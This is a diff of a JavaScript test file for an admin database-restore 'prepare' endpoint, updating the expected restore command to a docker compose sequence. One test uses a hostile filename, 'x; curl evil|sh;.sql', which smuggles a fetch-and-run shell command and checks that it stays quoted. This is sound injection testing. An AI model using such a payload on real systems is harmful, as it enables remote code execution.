@@ -149,7 +149,9 @@ describe('POST /api/admin/restore/prepare', () => {
 
     expect(res.status).toBe(200);
     expect(res.body.error).toBeNull();
-    expect(res.body.data.command).toBe(`./scripts/restore.sh '${validated.filename}'`);
+    expect(res.body.data.command).toBe(
+      `docker compose stop backend; docker compose run --rm --no-deps -T -e RESTORE_CONFIRM='${validated.filename}' --entrypoint sh backend /app/scripts/restore-apply.sh '${validated.filename}'; status=$?; docker compose up -d --no-deps backend; exit $status`,
+    );
     expect(res.body.data.filename).toBe(validated.filename);
     expect(res.body.data.backup).toEqual({
       sizeBytes: validated.sizeBytes,
@@ -168,7 +170,9 @@ describe('POST /api/admin/restore/prepare', () => {
     const res = await prepare({ filename: hostile });
 
     expect(res.status).toBe(200);
-    expect(res.body.data.command).toBe("./scripts/restore.sh 'x; curl evil|sh;.sql'");
+    expect(res.body.data.command).toBe(
+      "docker compose stop backend; docker compose run --rm --no-deps -T -e RESTORE_CONFIRM='x; curl evil|sh;.sql' --entrypoint sh backend /app/scripts/restore-apply.sh 'x; curl evil|sh;.sql'; status=$?; docker compose up -d --no-deps backend; exit $status",
+    );
   });
 
   it('never leaks the resolved path or the connection string', async () => {
